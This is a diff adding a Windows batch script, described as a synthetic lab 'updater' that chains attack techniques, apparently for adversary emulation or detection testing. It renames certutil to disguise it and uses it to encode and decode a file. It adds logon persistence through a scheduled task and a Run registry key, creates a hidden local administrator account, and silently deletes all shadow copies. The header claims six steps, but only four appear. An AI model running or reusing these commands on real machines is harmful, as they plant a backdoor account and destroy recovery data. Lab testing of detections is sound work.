@@ -1,0 +1,19 @@
+@echo off
+rem Synthetic lab sample: a fake "updater" that chains six attack steps. No payload, no network.
+rem It runs only inside the isolated lab VM. Do not run it anywhere else.
+
+rem 1. Hide a Windows tool under a new name, then use it to decode a file
+copy C:\Windows\System32\certutil.exe %TEMP%\svc-update.tmp
+%TEMP%\svc-update.tmp -encode C:\Windows\win.ini %TEMP%\stage.txt
+%TEMP%\svc-update.tmp -decode %TEMP%\stage.txt %TEMP%\stage.dat
+
+rem 2. Come back at every logon, in two ways
+schtasks /create /tn "Updater Check" /tr "cmd.exe /c exit" /sc onlogon /rl highest /f
+reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v UpdaterCheck /t REG_SZ /d "cmd.exe /c exit" /f
+
+rem 3. Leave an administrator account behind
+net user demo_helper /add
+net localgroup administrators demo_helper /add
+
+rem 4. Delete the restore copies, as ransomware does before encrypting
+vssadmin delete shadows /all /quiet
